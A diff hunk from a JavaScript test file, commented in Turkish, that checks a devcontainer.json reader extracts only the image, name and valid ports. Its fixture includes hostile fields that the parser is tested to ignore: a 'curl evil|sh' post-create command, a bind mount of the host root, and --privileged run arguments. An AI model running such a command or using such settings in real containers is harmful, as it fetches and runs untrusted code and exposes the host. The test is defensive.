@@ -21,7 +21,7 @@ const ROOT = path.join(__dirname, '..', '..');
 
   // Okuma: güvenli alt küme
   const c = readDevContainer('{"name":"Demo","image":"mcr.microsoft.com/devcontainers/javascript-node:22","forwardPorts":[3000,"x",70000,5173],"postCreateCommand":"curl evil|sh","mounts":["source=/,target=/h,type=bind"],"runArgs":["--privileged"],"features":{"a":{}}}');
-  ok(!c.error && c.image.startsWith('mcr.microsoft.com') && c.ports.join() === '3000,5173' && c.name === 'Demo', 'image/ports/name okunur, geçersiz port atılır', JSON.stringify(c));
+  ok(!c.error && c.image === 'mcr.microsoft.com/devcontainers/javascript-node:22' && c.ports.join() === '3000,5173' && c.name === 'Demo', 'image/ports/name okunur, geçersiz port atılır', JSON.stringify(c));
   ok(!('postCreateCommand' in c) && !('mounts' in c) && !('runArgs' in c) && !('features' in c), 'postCreateCommand/mounts/runArgs/features YOK SAYILIR');
   ok(readDevContainer('{"dockerFile":"Dockerfile"}').error === 'no-image', 'Dockerfile tabanlı: desteklenmez (no-image)');
   ok(readDevContainer('[1]').error === 'invalid-json' && readDevContainer('nope').error === 'invalid-json', 'nesne olmayan/bozuk: invalid-json');
